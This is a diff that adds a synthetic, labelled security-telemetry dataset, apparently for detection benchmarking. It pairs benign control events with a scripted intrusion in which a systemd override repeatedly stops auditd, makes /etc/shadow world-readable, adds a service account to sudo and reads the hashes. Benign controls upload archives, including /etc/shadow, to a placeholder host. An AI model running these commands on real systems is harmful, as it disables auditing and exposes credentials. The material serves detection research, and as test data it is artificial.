+        "user": "ops.release",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "与恶意cron同窗的合法临时脚本发布，同样是curl和文件落地但涉及公开目录与企业租户。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 8062,
+        "step": null,
+        "ta": [],
+        "pid": 30054,
+        "ppid": 30051,
+        "image": "/usr/bin/python3",
+        "parent": "/bin/bash",
+        "cmd": "python3 /var/tmp/.refresh-@TOKEN@.py --input /srv/catalog/public --output /var/tmp/refresh-@TOKEN@.tgz --request refresh-@TOKEN@",
+        "user": "ops.release",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "与恶意cron同窗的合法临时脚本发布，同样是curl和文件落地但涉及公开目录与企业租户。"
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 8063,
+        "step": null,
+        "ta": [],
+        "pid": 30054,
+        "path": "/srv/catalog/public/manifest.json",
+        "image": "/usr/bin/python3",
+        "sources": [
+          "ecar"
+        ],
+        "user": "ops.release",
+        "reason": "与恶意cron同窗的合法临时脚本发布，同样是curl和文件落地但涉及公开目录与企业租户。",
+        "action": "READ"
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 8067,
+        "step": null,
+        "ta": [],
+        "pid": 30054,
+        "path": "/var/tmp/refresh-@TOKEN@.tgz",
+        "image": "/usr/bin/python3",
+        "sources": [
+          "ecar"
+        ],
+        "user": "ops.release",
+        "reason": "与恶意cron同窗的合法临时脚本发布，同样是curl和文件落地但涉及公开目录与企业租户。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 8070,
+        "step": null,
+        "ta": [],
+        "pid": 30055,
+        "ppid": 30054,
+        "image": "/usr/bin/curl",
+        "parent": "/usr/bin/python3",
+        "cmd": "curl --data-binary @/var/tmp/refresh-@TOKEN@.tgz https://api.@TOKEN@.example/tenants/corporate/refresh",
+        "user": "ops.release",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "与恶意cron同窗的合法临时脚本发布，同样是curl和文件落地但涉及公开目录与企业租户。"
+      },
+      {
+        "kind": "network",
+        "host": "db",
+        "t": 8071,
+        "step": null,
+        "ta": [],
+        "pid": 30055,
+        "dst": "@EXT@",
+        "port": 443,
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar",
+          "zeek"
+        ],
+        "user": "ops.release",
+        "reason": "与恶意cron同窗的合法临时脚本发布，同样是curl和文件落地但涉及公开目录与企业租户。",
+        "tls": true,
+        "sni": "api.@TOKEN@.example",
+        "uri": "/tenants/corporate/refresh",
+        "method": "POST",
+        "body_bytes": 8421234,
+        "response_bytes": 164
+      },
+      {
+        "kind": "syslog",
+        "host": "db",
+        "t": 8073,
+        "step": null,
+        "ta": [],
+        "pid": 30054,
+        "program": "release-worker",
+        "msg": "request_id=refresh-@TOKEN@ result=delivered destination=api.@TOKEN@.example/tenants/corporate/refresh",
+        "user": "ops.release",
+        "reason": "与恶意cron同窗的合法临时脚本发布，同样是curl和文件落地但涉及公开目录与企业租户。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 8080,
+        "step": null,
+        "ta": [],
+        "pid": 30056,
+        "ppid": 30051,
+        "image": "/usr/bin/rm",
+        "parent": "/bin/bash",
+        "cmd": "rm -f /var/tmp/refresh-@TOKEN@.tgz /var/tmp/.refresh-@TOKEN@.py",
+        "user": "ops.release",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "与恶意cron同窗的合法临时脚本发布，同样是curl和文件落地但涉及公开目录与企业租户。"
+      },
+      {
+        "kind": "end",
+        "host": "db",
+        "t": 8081,
+        "step": null,
+        "ta": [],
+        "user": "ops.release",
+        "reason": "与恶意cron同窗的合法临时脚本发布，同样是curl和文件落地但涉及公开目录与企业租户。",
+        "pid": 30054,
+        "image": "/usr/bin/python3"
+      },
+      {
+        "kind": "syslog",
+        "host": "db",
+        "t": 8085,
+        "step": null,
+        "ta": [],
+        "pid": 30050,
+        "program": "sshd",
+        "msg": "pam_unix(sshd:session): session closed for user ops.release",
+        "user": "ops.release",
+        "reason": "与恶意cron同窗的合法临时脚本发布，同样是curl和文件落地但涉及公开目录与企业租户。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 8090,
+        "step": null,
+        "ta": [],
+        "pid": 30100,
+        "ppid": 1,
+        "image": "/usr/bin/python3",
+        "parent": "/usr/lib/systemd/systemd",
+        "cmd": "/usr/bin/python3 /opt/catalog/bin/worker.py --job 30100 --tenant corporate",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "root正式备份任务也读取/etc/shadow并传公网，经gpg加密并保留企业存储回执；凭文件路径与root身份均不能独立判攻击。"
+      },
+      {
+        "kind": "syslog",
+        "host": "db",
+        "t": 8091,
+        "step": null,
+        "ta": [],
+        "pid": 30100,
+        "program": "catalog-worker",
+        "msg": "job_id=30100 policy=archive-v4 source=/etc/shadow recipients=archive-escrow@@DOMAIN@ target=api.@TOKEN@.example",
+        "user": "root",
+        "reason": "root正式备份任务也读取/etc/shadow并传公网，经gpg加密并保留企业存储回执；凭文件路径与root身份均不能独立判攻击。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 8093,
+        "step": null,
+        "ta": [],
+        "pid": 30101,
+        "ppid": 30100,
+        "image": "/usr/bin/tar",
+        "parent": "/usr/bin/python3",
+        "cmd": "tar -czf /var/backups/pgsql/exports-@TOKEN@.tgz /etc/shadow",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "root正式备份任务也读取/etc/shadow并传公网，经gpg加密并保留企业存储回执；凭文件路径与root身份均不能独立判攻击。"
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 8094,
+        "step": null,
+        "ta": [],
+        "pid": 30101,
+        "path": "/etc/shadow",
+        "image": "/usr/bin/tar",
+        "sources": [
+          "ecar"
+        ],
+        "user": "root",
+        "reason": "root正式备份任务也读取/etc/shadow并传公网，经gpg加密并保留企业存储回执；凭文件路径与root身份均不能独立判攻击。",
+        "action": "READ"
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 8096,
+        "step": null,
+        "ta": [],
+        "pid": 30101,
+        "path": "/var/backups/pgsql/exports-@TOKEN@.tgz",
+        "image": "/usr/bin/tar",
+        "sources": [
+          "ecar"
+        ],
+        "user": "root",
+        "reason": "root正式备份任务也读取/etc/shadow并传公网，经gpg加密并保留企业存储回执；凭文件路径与root身份均不能独立判攻击。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 8098,
+        "step": null,
+        "ta": [],
+        "pid": 30102,
+        "ppid": 30100,
+        "image": "/usr/bin/gpg",
+        "parent": "/usr/bin/python3",
+        "cmd": "gpg --batch --yes --encrypt --recipient archive-escrow@@DOMAIN@ --output /var/backups/pgsql/exports-@TOKEN@.tgz.gpg /var/backups/pgsql/exports-@TOKEN@.tgz",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "root正式备份任务也读取/etc/shadow并传公网，经gpg加密并保留企业存储回执；凭文件路径与root身份均不能独立判攻击。"
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 8099,
+        "step": null,
+        "ta": [],
+        "pid": 30102,
+        "path": "/var/backups/pgsql/exports-@TOKEN@.tgz.gpg",
+        "image": "/usr/bin/gpg",
+        "sources": [
+          "ecar"
+        ],
+        "user": "root",
+        "reason": "root正式备份任务也读取/etc/shadow并传公网，经gpg加密并保留企业存储回执；凭文件路径与root身份均不能独立判攻击。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 8102,
+        "step": null,
+        "ta": [],
+        "pid": 30103,
+        "ppid": 30100,
+        "image": "/usr/bin/curl",
+        "parent": "/usr/bin/python3",
+        "cmd": "curl --upload-file /var/backups/pgsql/exports-@TOKEN@.tgz.gpg https://api.@TOKEN@.example/tenants/corporate/archive/30100",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "root正式备份任务也读取/etc/shadow并传公网，经gpg加密并保留企业存储回执；凭文件路径与root身份均不能独立判攻击。"
+      },
+      {
+        "kind": "network",
+        "host": "db",
+        "t": 8103,
+        "step": null,
+        "ta": [],
+        "pid": 30103,
+        "dst": "@EXT@",
+        "port": 443,
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar",
+          "zeek"
+        ],
+        "user": "root",
+        "reason": "root正式备份任务也读取/etc/shadow并传公网，经gpg加密并保留企业存储回执；凭文件路径与root身份均不能独立判攻击。",
+        "tls": true,
+        "sni": "api.@TOKEN@.example",
+        "uri": "/tenants/corporate/archive/30100",
+        "method": "PUT",
+        "body_bytes": 12280193,
+        "response_bytes": 281
+      },
+      {
+        "kind": "syslog",
+        "host": "db",
+        "t": 8110,
+        "step": null,
+        "ta": [],
+        "pid": 30100,
+        "program": "catalog-worker",
+        "msg": "job_id=30100 receipt_id=r-30100-@TOKEN@ storage_class=regulated retention_days=90",
+        "user": "root",
+        "reason": "root正式备份任务也读取/etc/shadow并传公网，经gpg加密并保留企业存储回执；凭文件路径与root身份均不能独立判攻击。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 8113,
+        "step": null,
+        "ta": [],
+        "pid": 30104,
+        "ppid": 30100,
+        "image": "/usr/bin/rm",
+        "parent": "/usr/bin/python3",
+        "cmd": "rm -f /var/backups/pgsql/exports-@TOKEN@.tgz /var/backups/pgsql/exports-@TOKEN@.tgz.gpg",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "root正式备份任务也读取/etc/shadow并传公网，经gpg加密并保留企业存储回执；凭文件路径与root身份均不能独立判攻击。"
+      },
+      {
+        "kind": "end",
+        "host": "db",
+        "t": 8116,
+        "step": null,
+        "ta": [],
+        "user": "root",
+        "reason": "root正式备份任务也读取/etc/shadow并传公网，经gpg加密并保留企业存储回执；凭文件路径与root身份均不能独立判攻击。",
+        "pid": 30100,
+        "image": "/usr/bin/python3"
+      },
+      {
+        "kind": "syslog",
+        "host": "db",
+        "t": 175000,
+        "step": null,
+        "ta": [],
+        "pid": 30201,
+        "program": "CRON",
+        "msg": "(root) CMD (curl -fsS http://@LINUX_IP@:8080/health)",
+        "reason": "同一旧PID在后续正常探活时复用，不能把实例内ID扩大到整段时间。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 175001,
+        "step": null,
+        "ta": [],
+        "pid": 30201,
+        "ppid": 901,
+        "image": "/usr/bin/curl",
+        "parent": "/usr/sbin/cron",
+        "cmd": "curl -fsS http://@LINUX_IP@:8080/health",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ],
+        "instance": "health-after-reuse",
+        "reason": "同工具、账号和内部目的的正常健康检查。"
+      },
+      {
+        "kind": "network",
+        "host": "db",
+        "t": 175002,
+        "step": null,
+        "ta": [],
+        "pid": 30201,
+        "dst": "@LINUX_IP@",
+        "port": 8080,
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar",
+          "zeek"
+        ],
+        "user": "root",
+        "service": "http",
+        "uri": "/health",
+        "method": "GET",
+        "body_bytes": 0,
+        "response_bytes": 74,
+        "reason": "正常检查与敏感文件POST行为不同。"
+      }
+    ],
+    "notes": [
+      "正例只使用既有账号、系统程序、原有配置与内网；没有CREATE文件事件，没有新外部地址。",
+      "这里TA0006由直接读取/etc/shadow和/etc/gshadow并明文POST支持；内网暂存未标TA0010，不能把上传一概等同外泄。",
+      "root受控会话可修改本人cron；任务定时为UTC02:15，首次t=8100，之后严格相隔86400秒。",
+      "公网新脚本和shadow读取均出现在正常控制中，正常备份依据独立父链、gpg加密及既有企业存储政策判定。",
+      "既有状态由窗口初期crontab -l及READ记录、同curl与内部端点探活直接呈现；恶意激活跨UTC四天。"
+    ]
+  },
+  {
+    "key": "service_override",
+    "title": "已有服务配置跨天激活审计关闭与权限放宽",
+    "focus": [
+      "已有工具和配置的持续滥用",
+      "内网既有维护账号",
+      "跨三天系统服务动作",
+      "正常新文件完整公网链"
+    ],
+    "steps": {
+      "S1": "内部维护来源会话被滥用",
+      "S2": "通过既有sudo授权进入root shell",
+      "S3": "改写已有服务覆盖文件并重载配置",
+      "S4": "数天内多次由systemd激活同一覆盖命令",
+      "S5": "服务派生进程停止安全审计",
+      "S6": "放宽凭据文件权限并授予服务账号sudo组成员身份",
+      "S7": "已有服务账号读取被放宽权限的凭据文件"
+    },
+    "events": [
+      {
+        "kind": "login",
+        "host": "linux",
+        "t": 50,
+        "step": null,
+        "ta": [],
+        "pid": 1210,
+        "user": "ops.platform",
+        "src": "@WS_IP@",
+        "logon_id": "ssh-platform-baseline",
+        "sources": [
+          "ecar",
+          "syslog"
+        ],
+        "reason": "窗口初期已有内部维护账号和会话。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 51,
+        "step": null,
+        "ta": [],
+        "pid": 1211,
+        "ppid": 1210,
+        "image": "/bin/bash",
+        "parent": "/usr/sbin/sshd",
+        "cmd": "-bash",
+        "user": "ops.platform",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "正常维护shell的独立实例。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 60,
+        "step": null,
+        "ta": [],
+        "pid": 1212,
+        "ppid": 1211,
+        "image": "/usr/bin/sudo",
+        "parent": "/bin/bash",
+        "cmd": "sudo systemctl status catalog-worker.service",
+        "user": "ops.platform",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "该账号的sudo权限和程序早已用于合法维护。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 61,
+        "step": null,
+        "ta": [],
+        "pid": 1213,
+        "ppid": 1212,
+        "image": "/usr/bin/systemctl",
+        "parent": "/usr/bin/sudo",
+        "cmd": "systemctl status catalog-worker.service",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "既有systemctl正常状态查询，不能靠新程序名识别后续攻击。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 200,
+        "step": null,
+        "ta": [],
+        "pid": 1280,
+        "ppid": 1,
+        "image": "/bin/sh",
+        "parent": "/usr/lib/systemd/systemd",
+        "cmd": "sh -c 'systemctl is-active catalog-worker.service; chmod 0750 /var/cache/catalog; usermod -aG catalog-readers report.reader; runuser -u svc.catalog -- /usr/bin/cat /srv/catalog/public/version.txt'",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "已有系统shell和服务的正常查询。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 210,
+        "step": null,
+        "ta": [],
+        "pid": 1281,
+        "ppid": 1280,
+        "image": "/usr/bin/chmod",
+        "parent": "/bin/sh",
+        "cmd": "chmod 0750 /var/cache/catalog",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "常见系统chmod程序已用于正常目录权限维护。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 220,
+        "step": null,
+        "ta": [],
+        "pid": 1282,
+        "ppid": 1280,
+        "image": "/usr/sbin/usermod",
+        "parent": "/bin/sh",
+        "cmd": "usermod -aG catalog-readers report.reader",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "既有账号组管理程序正常分配只读报表组；不同于后续sudo组提权。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 230,
+        "step": null,
+        "ta": [],
+        "pid": 1283,
+        "ppid": 1280,
+        "image": "/usr/sbin/runuser",
+        "parent": "/bin/sh",
+        "cmd": "runuser -u svc.catalog -- /usr/bin/cat /srv/catalog/public/version.txt",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "既有runuser合法检查服务账号读取公开版本文件。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 231,
+        "step": null,
+        "ta": [],
+        "pid": 1284,
+        "ppid": 1283,
+        "image": "/usr/bin/cat",
+        "parent": "/usr/sbin/runuser",
+        "cmd": "cat /srv/catalog/public/version.txt",
+        "user": "svc.catalog",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "与后续读shadow相同程序账号，读取对象不同。"
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 232,
+        "step": null,
+        "ta": [],
+        "pid": 1284,
+        "path": "/srv/catalog/public/version.txt",
+        "image": "/usr/bin/cat",
+        "sources": [
+          "ecar"
+        ],
+        "user": "svc.catalog",
+        "action": "READ",
+        "reason": "服务账号原本可读公开版本文件。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 300,
+        "step": null,
+        "ta": [],
+        "pid": 1300,
+        "ppid": 1,
+        "image": "/usr/bin/python3",
+        "parent": "/usr/lib/systemd/systemd",
+        "cmd": "/usr/bin/python3 /opt/catalog/bin/worker.py --queue catalog",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "已存在catalog-worker服务的原始程序，非新服务。"
+      },
+      {
+        "kind": "syslog",
+        "host": "linux",
+        "t": 301,
+        "step": null,
+        "ta": [],
+        "pid": 1,
+        "program": "systemd",
+        "msg": "Started catalog-worker.service - Catalog queue worker.",
+        "reason": "既有服务的普通启动状态。"
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 302,
+        "step": null,
+        "ta": [],
+        "pid": 1300,
+        "path": "/etc/systemd/system/catalog-worker.service.d/override.conf",
+        "image": "/usr/bin/python3",
+        "sources": [
+          "ecar"
+        ],
+        "user": "root",
+        "action": "READ",
+        "reason": "覆盖文件事前已存在，后续仅修改其ExecStart内容。"
+      },
+      {
+        "kind": "login",
+        "host": "linux",
+        "t": 28800,
+        "step": "S1",
+        "ta": [],
+        "pid": 15000,
+        "user": "ops.platform",
+        "src": "@WS_IP@",
+        "logon_id": "ssh-15000",
+        "sources": [
+          "ecar",
+          "syslog"
+        ]
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 28801,
+        "step": "S1",
+        "ta": [
+          "TA0002"
+        ],
+        "pid": 15001,
+        "ppid": 15000,
+        "image": "/bin/bash",
+        "parent": "/usr/sbin/sshd",
+        "cmd": "-bash",
+        "user": "ops.platform",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 28820,
+        "step": "S2",
+        "ta": [],
+        "pid": 15010,
+        "ppid": 15001,
+        "image": "/usr/bin/sudo",
+        "parent": "/bin/bash",
+        "cmd": "sudo /bin/bash",
+        "user": "ops.platform",
+        "sources": [
+          "ecar",
+          "bash"
+        ]
+      },
+      {
+        "kind": "syslog",
+        "host": "linux",
+        "t": 28821,
+        "step": "S2",
+        "ta": [],
+        "pid": 15010,
+        "program": "sudo",
+        "msg": "ops.platform : TTY=pts/3 ; PWD=/home/ops.platform ; USER=root ; COMMAND=/bin/bash"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 28822,
+        "step": "S2",
+        "ta": [
+          "TA0002"
+        ],
+        "pid": 15011,
+        "ppid": 15010,
+        "image": "/bin/bash",
+        "parent": "/usr/bin/sudo",
+        "cmd": "/bin/bash",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 28840,
+        "step": "S3",
+        "ta": [
+          "TA0003"
+        ],
+        "pid": 15020,
+        "ppid": 15011,
+        "image": "/bin/sh",
+        "parent": "/bin/bash",
+        "cmd": "sh -c 'printf \"[Service]\\nExecStart=\\nExecStart=/bin/sh -c \\\"/usr/bin/systemctl stop auditd; /usr/bin/chmod 0644 /etc/shadow; /usr/sbin/usermod -aG sudo svc.catalog; /usr/sbin/runuser -u svc.catalog -- /usr/bin/cat /etc/shadow\\\"\\n\" > /etc/systemd/system/catalog-worker.service.d/override.conf'",
+        "user": "root",
+        "sources": [
+          "ecar",
+          "bash"
+        ]
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 28841,
+        "step": "S3",
+        "ta": [
+          "TA0003"
+        ],
+        "pid": 15020,
+        "path": "/etc/systemd/system/catalog-worker.service.d/override.conf",
+        "image": "/bin/sh",
+        "sources": [
+          "ecar"
+        ],
+        "user": "root",
+        "action": "MODIFY"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 28850,
+        "step": "S3",
+        "ta": [
+          "TA0003"
+        ],
+        "pid": 15021,
+        "ppid": 15011,
+        "image": "/usr/bin/systemctl",
+        "parent": "/bin/bash",
+        "cmd": "systemctl daemon-reload",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "syslog",
+        "host": "linux",
+        "t": 115200,
+        "step": "S4",
+        "ta": [
+          "TA0003"
+        ],
+        "pid": 1,
+        "program": "systemd",
+        "msg": "Starting catalog-worker.service - Catalog queue worker..."
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 115201,
+        "step": "S4",
+        "ta": [
+          "TA0002",
+          "TA0003"
+        ],
+        "pid": 31400,
+        "ppid": 1,
+        "image": "/bin/sh",
+        "parent": "/usr/lib/systemd/systemd",
+        "cmd": "/bin/sh -c \"/usr/bin/systemctl stop auditd; /usr/bin/chmod 0644 /etc/shadow; /usr/sbin/usermod -aG sudo svc.catalog; /usr/sbin/runuser -u svc.catalog -- /usr/bin/cat /etc/shadow\"",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 115202,
+        "step": "S5",
+        "ta": [
+          "TA0005"
+        ],
+        "pid": 31401,
+        "ppid": 31400,
+        "image": "/usr/bin/systemctl",
+        "parent": "/bin/sh",
+        "cmd": "systemctl stop auditd",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "syslog",
+        "host": "linux",
+        "t": 115203,
+        "step": "S5",
+        "ta": [
+          "TA0005"
+        ],
+        "pid": 1,
+        "program": "systemd",
+        "msg": "Stopped auditd.service - Security Auditing Service."
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 115204,
+        "step": "S6",
+        "ta": [
+          "TA0005"
+        ],
+        "pid": 31402,
+        "ppid": 31400,
+        "image": "/usr/bin/chmod",
+        "parent": "/bin/sh",
+        "cmd": "chmod 0644 /etc/shadow",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 115205,
+        "step": "S6",
+        "ta": [
+          "TA0005"
+        ],
+        "pid": 31402,
+        "path": "/etc/shadow",
+        "image": "/usr/bin/chmod",
+        "sources": [
+          "ecar"
+        ],
+        "user": "root",
+        "action": "MODIFY"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 115206,
+        "step": "S6",
+        "ta": [
+          "TA0003",
+          "TA0004"
+        ],
+        "pid": 31403,
+        "ppid": 31400,
+        "image": "/usr/sbin/usermod",
+        "parent": "/bin/sh",
+        "cmd": "usermod -aG sudo svc.catalog",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "syslog",
+        "host": "linux",
+        "t": 115207,
+        "step": "S6",
+        "ta": [
+          "TA0003",
+          "TA0004"
+        ],
+        "pid": 31403,
+        "program": "usermod",
+        "msg": "add 'svc.catalog' to group 'sudo'"
+      },
+      {
+        "kind": "syslog",
+        "host": "linux",
+        "t": 201600,
+        "step": "S4",
+        "ta": [
+          "TA0003"
+        ],
+        "pid": 1,
+        "program": "systemd",
+        "msg": "Starting catalog-worker.service - Catalog queue worker..."
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 201601,
+        "step": "S4",
+        "ta": [
+          "TA0002",
+          "TA0003"
+        ],
+        "pid": 31500,
+        "ppid": 1,
+        "image": "/bin/sh",
+        "parent": "/usr/lib/systemd/systemd",
+        "cmd": "/bin/sh -c \"/usr/bin/systemctl stop auditd; /usr/bin/chmod 0644 /etc/shadow; /usr/sbin/usermod -aG sudo svc.catalog; /usr/sbin/runuser -u svc.catalog -- /usr/bin/cat /etc/shadow\"",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 201602,
+        "step": "S5",
+        "ta": [
+          "TA0005"
+        ],
+        "pid": 31501,
+        "ppid": 31500,
+        "image": "/usr/bin/systemctl",
+        "parent": "/bin/sh",
+        "cmd": "systemctl stop auditd",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "syslog",
+        "host": "linux",
+        "t": 201603,
+        "step": "S5",
+        "ta": [
+          "TA0005"
+        ],
+        "pid": 1,
+        "program": "systemd",
+        "msg": "Stopped auditd.service - Security Auditing Service."
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 201604,
+        "step": "S6",
+        "ta": [
+          "TA0005"
+        ],
+        "pid": 31502,
+        "ppid": 31500,
+        "image": "/usr/bin/chmod",
+        "parent": "/bin/sh",
+        "cmd": "chmod 0644 /etc/shadow",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 201605,
+        "step": "S6",
+        "ta": [
+          "TA0005"
+        ],
+        "pid": 31502,
+        "path": "/etc/shadow",
+        "image": "/usr/bin/chmod",
+        "sources": [
+          "ecar"
+        ],
+        "user": "root",
+        "action": "MODIFY"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 201606,
+        "step": "S6",
+        "ta": [
+          "TA0003",
+          "TA0004"
+        ],
+        "pid": 31503,
+        "ppid": 31500,
+        "image": "/usr/sbin/usermod",
+        "parent": "/bin/sh",
+        "cmd": "usermod -aG sudo svc.catalog",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "syslog",
+        "host": "linux",
+        "t": 288000,
+        "step": "S4",
+        "ta": [
+          "TA0003"
+        ],
+        "pid": 1,
+        "program": "systemd",
+        "msg": "Starting catalog-worker.service - Catalog queue worker..."
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 288001,
+        "step": "S4",
+        "ta": [
+          "TA0002",
+          "TA0003"
+        ],
+        "pid": 31600,
+        "ppid": 1,
+        "image": "/bin/sh",
+        "parent": "/usr/lib/systemd/systemd",
+        "cmd": "/bin/sh -c \"/usr/bin/systemctl stop auditd; /usr/bin/chmod 0644 /etc/shadow; /usr/sbin/usermod -aG sudo svc.catalog; /usr/sbin/runuser -u svc.catalog -- /usr/bin/cat /etc/shadow\"",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 288002,
+        "step": "S5",
+        "ta": [
+          "TA0005"
+        ],
+        "pid": 31601,
+        "ppid": 31600,
+        "image": "/usr/bin/systemctl",
+        "parent": "/bin/sh",
+        "cmd": "systemctl stop auditd",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "syslog",
+        "host": "linux",
+        "t": 288003,
+        "step": "S5",
+        "ta": [
+          "TA0005"
+        ],
+        "pid": 1,
+        "program": "systemd",
+        "msg": "Stopped auditd.service - Security Auditing Service."
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 288004,
+        "step": "S6",
+        "ta": [
+          "TA0005"
+        ],
+        "pid": 31602,
+        "ppid": 31600,
+        "image": "/usr/bin/chmod",
+        "parent": "/bin/sh",
+        "cmd": "chmod 0644 /etc/shadow",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 288005,
+        "step": "S6",
+        "ta": [
+          "TA0005"
+        ],
+        "pid": 31602,
+        "path": "/etc/shadow",
+        "image": "/usr/bin/chmod",
+        "sources": [
+          "ecar"
+        ],
+        "user": "root",
+        "action": "MODIFY"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 288006,
+        "step": "S6",
+        "ta": [
+          "TA0003",
+          "TA0004"
+        ],
+        "pid": 31603,
+        "ppid": 31600,
+        "image": "/usr/sbin/usermod",
+        "parent": "/bin/sh",
+        "cmd": "usermod -aG sudo svc.catalog",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "login",
+        "host": "linux",
+        "t": 114990,
+        "step": null,
+        "ta": [],
+        "pid": 31200,
+        "user": "ops.platform",
+        "src": "@EXT@",
+        "logon_id": "ssh-31200",
+        "sources": [
+          "ecar",
+          "syslog"
+        ],
+        "reason": "同维护账号下载执行新worker脚本并向同公网SaaS交付公开内容，来源工作站和时间不能单独判定。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 114991,
+        "step": null,
+        "ta": [],
+        "pid": 31201,
+        "ppid": 31200,
+        "image": "/bin/bash",
+        "parent": "/usr/sbin/sshd",
+        "cmd": "-bash",
+        "user": "ops.platform",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同维护账号下载执行新worker脚本并向同公网SaaS交付公开内容，来源工作站和时间不能单独判定。"
+      },
+      {
+        "kind": "syslog",
+        "host": "linux",
+        "t": 114992,
+        "step": null,
+        "ta": [],
+        "pid": 31201,
+        "program": "release-worker",
+        "msg": "request_id=worker-@TOKEN@ target=/srv/catalog/public artifact_sha256=7cb1a9ad1ce8f4196c9c61812e2661678d350a5d5294687d59f2c66d802664c0",
+        "user": "ops.platform",
+        "reason": "同维护账号下载执行新worker脚本并向同公网SaaS交付公开内容，来源工作站和时间不能单独判定。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 114995,
+        "step": null,
+        "ta": [],
+        "pid": 31202,
+        "ppid": 31201,
+        "image": "/usr/bin/curl",
+        "parent": "/bin/bash",
+        "cmd": "curl -fsS https://api.@TOKEN@.example/assets/worker.py -o /var/tmp/.worker-@TOKEN@.py",
+        "user": "ops.platform",
+        "sources": [
+          "ecar"
+        ],
